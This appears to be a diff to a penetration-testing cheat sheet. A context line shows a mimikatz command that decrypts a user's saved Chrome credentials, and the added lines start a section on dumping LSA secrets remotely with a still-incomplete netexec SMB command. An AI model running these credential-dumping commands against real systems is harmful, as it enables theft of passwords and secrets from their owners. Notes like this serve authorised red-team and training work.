@@ -104,3 +104,9 @@ mimikatz # dpapi::chrome /in:"C:\Users\bob\AppData\Local\Google\Chrome\User Data
 
 ---
 
+## Remote Dumping
+
+#### Dumping LSA secrets remotely
+```bash
+netexec smb <TARGET IP> 
+```
